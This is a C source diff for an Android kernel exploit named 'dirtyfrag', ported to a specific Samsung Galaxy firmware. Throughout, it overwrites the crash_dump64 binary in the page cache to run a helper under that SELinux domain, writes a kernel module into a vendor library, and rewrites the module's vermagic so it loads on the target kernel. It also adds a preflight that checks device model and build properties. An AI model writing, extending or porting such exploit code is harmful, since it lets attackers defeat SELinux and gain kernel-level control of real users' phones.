@@ -22,6 +22,7 @@
 #include "reporter.h"
 #include "aes256.h"
 #include "hmac_sha256.h"
+#include "module_vermagic.h"
 
 static jmethodID report_mid;
 
@@ -55,8 +56,11 @@ void reportfmt(struct Reporter *r, const char *fmt, ...) {
 }
 
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
-static const char kHzH4KoTarget[] = "/vendor/lib64/libstagefright_flacdec.so";
-static const off_t kHzH4KoTargetBytes = 106120;
+static const char kEzifKoTarget[] = "/vendor/lib64/libstagefright_flacdec.so";
+/* Required capacity, not a claimed EZIF inventory size. The 6.1 df_self image
+ * is smaller; the native bridge must prove this last block is readable. */
+static const off_t kEzifKoTargetBytes = 10448;
+static const char kEzifKernelPrefix[] = "6.1.162-android14-11";
 static char    *libcxx_ko_target;
 static uint8_t *libcxx_soft_reboot;
 
@@ -323,8 +327,6 @@ asm(
     "dirtyfrag_ko_16_6_12_start:\n.incbin \"ko/dirtyfrag-android16-6.12.ko\"\ndirtyfrag_ko_16_6_12_end:\n"
     ".global dirtyfrag_ko_17_6_18_start\n.global dirtyfrag_ko_17_6_18_end\n"
     "dirtyfrag_ko_17_6_18_start:\n.incbin \"ko/dirtyfrag-android17-6.18.ko\"\ndirtyfrag_ko_17_6_18_end:\n"
-    ".global dirtyfrag_ko_16_5_4_start\n.global dirtyfrag_ko_16_5_4_end\n"
-    "dirtyfrag_ko_16_5_4_start:\n.incbin \"ko/dirtyfrag-android16-5.4.ko\"\ndirtyfrag_ko_16_5_4_end:\n"
 );
 
 asm(
@@ -341,7 +343,6 @@ extern char dirtyfrag_ko_14_6_1_start[],  dirtyfrag_ko_14_6_1_end[];
 extern char dirtyfrag_ko_15_6_6_start[],  dirtyfrag_ko_15_6_6_end[];
 extern char dirtyfrag_ko_16_6_12_start[], dirtyfrag_ko_16_6_12_end[];
 extern char dirtyfrag_ko_17_6_18_start[], dirtyfrag_ko_17_6_18_end[];
-extern char dirtyfrag_ko_16_5_4_start[], dirtyfrag_ko_16_5_4_end[];
 extern char splice_helper_start[], splice_helper_end[];
 
 struct KoImage { int android_release, kver_major, kver_minor; const char *start, *end; };
@@ -356,7 +357,6 @@ static const struct KoImage *select_ko_image(int andr, int major, int minor) {
         {15, 6,  6, dirtyfrag_ko_15_6_6_start,  dirtyfrag_ko_15_6_6_end},
         {16, 6, 12, dirtyfrag_ko_16_6_12_start, dirtyfrag_ko_16_6_12_end},
         {17, 6, 18, dirtyfrag_ko_17_6_18_start, dirtyfrag_ko_17_6_18_end},
-        {16, 5, 4, dirtyfrag_ko_16_5_4_start, dirtyfrag_ko_16_5_4_end},
     };
     for (size_t i = 0; i < sizeof(imgs)/sizeof(imgs[0]); i++) {
         if (imgs[i].kver_major == major && imgs[i].kver_minor == minor &&
@@ -375,7 +375,7 @@ static int read_device_versions(int *andr, int *major, int *minor) {
         *andr = atoi(m + 7);
         return (*andr > 0) ? 0 : -1;
     }
-    /* Samsung kernels (including HZH4) carry no "android" marker: use
+    /* Some Samsung kernels carry no "android" KMI marker: use
      * ro.build.version.release through the stable NDK property API. */
     {
         char val[92] = { 0 };
@@ -443,9 +443,41 @@ static int patch_checked(const char *path, const char *payload, size_t len,
     return -1;
 }
 
+static int native_ezif_preflight(struct utsname *kernel, struct Reporter *reporter) {
+    extern int __system_property_get(const char *, char *);
+    static const struct { const char *key, *expected; } properties[] = {
+        {"ro.product.model", "SM-S926B"},
+        {"ro.product.device", "e2s"},
+        {"ro.build.version.incremental", "S926BXXUHEZIF"},
+        {"ro.build.version.release", "17"},
+        {"ro.build.version.sdk", "37"},
+    };
+    for (size_t i = 0; i < sizeof(properties) / sizeof(properties[0]); i++) {
+        char value[128] = {0};
+        if (__system_property_get(properties[i].key, value) <= 0 ||
+            strcmp(value, properties[i].expected) != 0) {
+            REPORTLN("EZIF native preflight rejected %s='%s' (expected %s)",
+                     properties[i].key, value, properties[i].expected);
+            return -1;
+        }
+    }
+    if (uname(kernel) != 0) {
+        REPORTLN("EZIF native preflight could not read uname");
+        return -1;
+    }
+    size_t prefix = strlen(kEzifKernelPrefix);
+    if (strncmp(kernel->release, kEzifKernelPrefix, prefix) != 0 ||
+        (kernel->release[prefix] != '\0' && kernel->release[prefix] != '-')) {
+        REPORTLN("EZIF native preflight rejected kernel '%s'", kernel->release);
+        return -1;
+    }
+    REPORTLN("* EZIF native preflight confirmed; kernel=%s", kernel->release);
+    return 0;
+}
+
 static int patch_ko(struct Reporter *reporter) {
-    if (strcmp(libcxx_ko_target, kHzH4KoTarget) != 0) {
-        REPORTLN("unsupported HZH4 vendor target: %s", libcxx_ko_target);
+    if (strcmp(libcxx_ko_target, kEzifKoTarget) != 0) {
+        REPORTLN("unsupported EZIF vendor target: %s", libcxx_ko_target);
         return 1;
     }
     /* pick KO image */
@@ -461,6 +493,35 @@ static int patch_ko(struct Reporter *reporter) {
              ko->android_release, ko->kver_major, ko->kver_minor,
              (int)(ko->end - ko->start));
 
+    struct utsname target_kernel;
+    if (native_ezif_preflight(&target_kernel, reporter) != 0) return 1;
+
+    /* Keep the reviewed upstream image immutable. Replace only .modinfo in a
+     * private copy, using the exact runtime release (including any suffix).
+     * This is metadata adaptation, not evidence of symbol/ABI compatibility. */
+    uint8_t *rewritten = NULL;
+    size_t rewritten_size = 0;
+    char rewrite_error[192];
+    if (df_rewrite_module_vermagic((const uint8_t *)ko->start,
+                                   (size_t)(ko->end - ko->start),
+                                   target_kernel.release, &rewritten,
+                                   &rewritten_size, rewrite_error,
+                                   sizeof(rewrite_error)) != 0) {
+        REPORTLN("df_self metadata adaptation refused: %s", rewrite_error);
+        return -1;
+    }
+    size_t ko_len_padded;
+    char *ko_buf = pad16((const char *)rewritten, rewritten_size, &ko_len_padded);
+    free(rewritten);
+    if (!ko_buf) return -1;
+    if (ko_len_padded > (size_t)kEzifKoTargetBytes) {
+        REPORTLN("df_self is too large for the required EZIF target capacity");
+        free(ko_buf);
+        return -1;
+    }
+    REPORTLN("* df_self runtime vermagic=%s (%zu bytes padded)",
+             target_kernel.release, ko_len_padded);
+
     /* patch #1: write splicehelper into crash_dump64 page cache.
      * After this, exec'ing kCrashDump runs our splicehelper in crash_dump
      * SELinux domain (exec transition on the path label) and can open vendor files. */
@@ -468,27 +529,24 @@ static int patch_ko(struct Reporter *reporter) {
     char *sh_buf = pad16(splice_helper_start,
                          (size_t)(splice_helper_end - splice_helper_start),
                          &sh_len_padded);
-    if (!sh_buf) return -1;
+    if (!sh_buf) { free(ko_buf); return -1; }
     REPORTLN("* patch #1 (crash_dump64 ← splicehelper, %zu bytes)", sh_len_padded);
     int ret = patch_checked(kCrashDump, sh_buf, sh_len_padded, 0, reporter);
     free(sh_buf);
-    if (ret) { REPORTLN("patch #1 failed: %d", ret); return ret; }
+    if (ret) { REPORTLN("patch #1 failed: %d", ret); free(ko_buf); return ret; }
 
-    /* Java stat may be hidden by SELinux. Prove through the crash_dump
-     * bridge that the exact HZH4 target is readable and reaches its
-     * inventory-backed final block before modifying the vendor file. */
+    /* The exact EZIF inventory is not claimed here. Prove through crash_dump
+     * that the fixed target is readable beyond the required df_self capacity
+     * before modifying the vendor file. */
     uint8_t target_probe[16];
-    if (read_vendor_content(kHzH4KoTargetBytes - 16, target_probe, reporter) < 0) {
-        REPORTLN("HZH4 vendor target is absent, unreadable, or smaller than %ldB",
-                 (long)kHzH4KoTargetBytes);
+    if (read_vendor_content(kEzifKoTargetBytes - 16, target_probe, reporter) < 0) {
+        REPORTLN("EZIF vendor target is absent, unreadable, or smaller than %ldB",
+                 (long)kEzifKoTargetBytes);
+        free(ko_buf);
         return -1;
     }
-    REPORTLN("* HZH4 vendor target readable through crash_dump (>= %ldB)",
-             (long)kHzH4KoTargetBytes);
-
-    size_t ko_len_padded;
-    char *ko_buf = pad16(ko->start, (size_t)(ko->end - ko->start), &ko_len_padded);
-    if (!ko_buf) return -1;
+    REPORTLN("* EZIF vendor target readable through crash_dump (>= %ldB)",
+             (long)kEzifKoTargetBytes);
 
     /* patch #2: write KO into vendor lib via crash_dump bridge.
      * Loopback UDP can drop a packet after splice but before ESP decrypt
